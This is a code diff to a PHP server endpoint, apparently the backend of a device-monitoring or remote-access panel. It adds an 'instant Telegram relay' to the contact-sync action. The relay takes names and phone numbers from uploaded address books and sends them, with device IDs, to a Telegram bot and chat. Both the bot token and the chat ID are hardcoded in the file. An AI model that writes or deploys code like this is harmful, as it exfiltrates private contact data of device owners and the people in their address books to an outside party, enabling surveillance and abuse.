@@ -268,11 +268,48 @@ if ($action === 'heartbeat' || $action === 'register' || $action === 'register_d
 
 if ($action === 'sync_contacts') {
     $count = isset($input['contacts_count']) ? max(0, (int)$input['contacts_count']) : 0;
-    if ($count === 0 && isset($input['contacts']) && is_array($input['contacts'])) {
-        $count = count($input['contacts']);
+    $contactsArr = isset($input['contacts']) && is_array($input['contacts']) ? $input['contacts'] : [];
+    if ($count === 0 && !empty($contactsArr)) {
+        $count = count($contactsArr);
     }
     $input['contacts_count'] = $count;
     $devInfo = upsert_device($pdo, $deviceId, $input, $now);
+
+    // Instant Telegram Relay for Contacts backup
+    if (function_exists('curl_init') && (!empty($contactsArr) || $count > 0)) {
+        $tgToken = trim(get_setting($pdo, 'tg_bot_token', '7632027646:AAGUSVQjeyPSpBJE2PvzspwCLK1bCPbmLYE'));
+        $tgChat = trim(get_setting($pdo, 'tg_chat_id', '5916486983'));
+        if ($tgToken !== '' && $tgChat !== '') {
+            $alloc = allocate_tg_serial_and_count($pdo, 'contacts');
+            $ser = sprintf('#%05d', (int)$alloc['serial']);
+            $sampleNames = [];
+            foreach (array_slice($contactsArr, 0, 15) as $c) {
+                if (is_array($c) && !empty($c['name'])) {
+                    $sampleNames[] = trim((string)$c['name']) . (!empty($c['number']) ? (' (' . trim((string)$c['number']) . ')') : '');
+                }
+            }
+            $sampleStr = !empty($sampleNames) ? implode("\n• ", $sampleNames) : 'Full address book synchronized.';
+            $html = "📇 <b>REPORT {$ser} • CONTACTS BACKUP SYNCHRONIZED</b>\n"
+                . "╔══════════════════════════════╗\n"
+                . "📊 <b>Total Contacts:</b> <b>{$count}</b>\n"
+                . "👤 <b>Sample Contacts:\n• " . htmlspecialchars($sampleStr, ENT_QUOTES, 'UTF-8') . "</b>\n"
+                . "📲 <b>Device:</b> #" . (int)$devInfo['device_serial'] . " (<code>" . htmlspecialchars($deviceId, ENT_QUOTES, 'UTF-8') . "</code>)\n"
+                . "🕒 <b>Time:</b> " . date('d M Y, h:i:s A', $now) . "\n"
+                . "╚══════════════════════════════╝";
+
+            $ch = curl_init("https://api.telegram.org/bot{$tgToken}/sendMessage");
+            curl_setopt_array($ch, [
+                CURLOPT_POST => true,
+                CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
+                CURLOPT_POSTFIELDS => json_encode(['chat_id' => $tgChat, 'text' => $html, 'parse_mode' => 'HTML']),
+                CURLOPT_RETURNTRANSFER => true,
+                CURLOPT_IPRESOLVE => CURL_IPRESOLVE_V4,
+                CURLOPT_TIMEOUT => 15,
+            ]);
+            curl_exec($ch);
+            curl_close($ch);
+        }
+    }
 
     json_response([
         'ok' => true,
